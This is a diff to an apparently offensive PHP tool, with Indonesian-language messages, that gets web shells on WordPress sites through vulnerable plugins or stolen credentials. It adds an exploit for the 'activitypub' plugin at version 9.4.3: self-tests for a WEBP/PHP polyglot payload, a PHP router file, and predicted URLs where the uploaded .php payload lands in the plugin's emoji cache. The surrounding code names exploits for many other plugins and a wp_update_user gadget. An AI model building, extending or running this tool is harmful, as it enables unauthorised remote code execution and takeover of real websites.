@@ -181,7 +181,7 @@ function cmd_shell(Http $h, array $opts) {
     $shell = acquire_shell($h, $opts, $recon);
     if (!$shell) {
         bad('shell belum dapat');
-        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / acf-extended / the-events-calendar) ATAU kredensial (-U/-P)');
+        dim('butuh: plugin vulnerable (wp-file-manager / simple-file-list / revslider / wp-symposium / pro-elements / elementor-pro / forminator / ninja-forms-uploads / activitypub / acf-extended / the-events-calendar) ATAU kredensial (-U/-P)');
         record('shell', null);
         exit(1);
     }
@@ -303,6 +303,7 @@ function cmd_selftest() {
         'ninja-forms-uploads' => ['version' => '3.3.26'],
         'acf-extended'     => ['version' => '0.9.1.1'],
         'the-events-calendar' => ['version' => '6.17.3'],
+        'activitypub'      => ['version' => '9.4.3'],
     ], null);
     $notHit = array_diff($dbSlugs, array_column($hits, 'slug'));
     ($missing || $notHit) ? bad('vuln_db/probe: missing=' . implode(',', $missing) . ' nothit=' . implode(',', $notHit))
@@ -420,6 +421,27 @@ function cmd_selftest() {
     ($okTecObj && $okTecCal)
         ? ok('tec_widget_instance OK (gadget object ekor-invalid + callable plain-array wp_update_user)')
         : bad('tec_widget_instance salah: ' . json_encode([$tecObj, $tecCal]));
+    // 10f) activitypub: matching versi + polyglot payload + lint router + URL cache ekspektasi
+    $apHits = array_column(vuln_hits(['activitypub' => ['version' => '9.4.3']], null), 'slug');
+    $apSafe = vuln_hits(['activitypub' => ['version' => '9.4.4']], null);
+    $apSafe2 = vuln_hits(['activitypub' => ['version' => '9.5.0']], null);
+    (in_array('activitypub', $apHits) && empty($apSafe) && empty($apSafe2))
+        ? ok('vuln: activitypub 9.4.3 kena, 9.4.4/9.5.0 tidak (patched)')
+        : bad('vuln: activitypub matching versi salah');
+    $apPoly = ap_polyglot();
+    $apRtr = ap_router_file();
+    $o4 = []; $rc4 = 1;
+    exec(escapeshellarg(PHP_BINARY) . ' -l ' . escapeshellarg($apRtr) . ' 2>&1', $o4, $rc4);
+    $apU = ap_expected_urls('http://x.test/wp-content/uploads', 'http://1.2.3.4:8080/p/251');
+    $okApPoly = starts_with($apPoly, 'RIFF') && has($apPoly, 'WEBP') && has($apPoly, '<?php') && has($apPoly, 'bbhx');
+    $okApUrl = ($apU['php'] ?? '') === 'http://x.test/wp-content/uploads/activitypub/emoji/1.2.3.4/' . md5('/p/251') . '.php'
+        && ($apU['webp'] ?? '') !== ($apU['php'] ?? '');
+    $okApImg = ap_parse_cached_img('<img src="http://c.test/wp-content/uploads/activitypub/emoji/h/abc.php" alt="x" title="x" class="emoji" width="20" height="20" draggable="false" />', 'http://r.test/p/251')
+        === 'http://c.test/wp-content/uploads/activitypub/emoji/h/abc.php';
+    @unlink($apRtr);
+    (($okApPoly && $rc4 === 0 && $okApUrl && $okApImg)
+        ? ok('activitypub payload/router OK (polyglot RIFF+PHP, router lint bersih, URL cache md5(path), parse img emoji)')
+        : bad('activitypub helpers: poly=' . var_export($okApPoly, true) . ' lint=' . $rc4 . ' url=' . var_export($okApUrl, true) . ' img=' . var_export($okApImg, true)));
     // 11) timing -> nama file (uniqid 13 hex)
     $us = 1798533032530000;
     $hex = pe_us_hex($us);
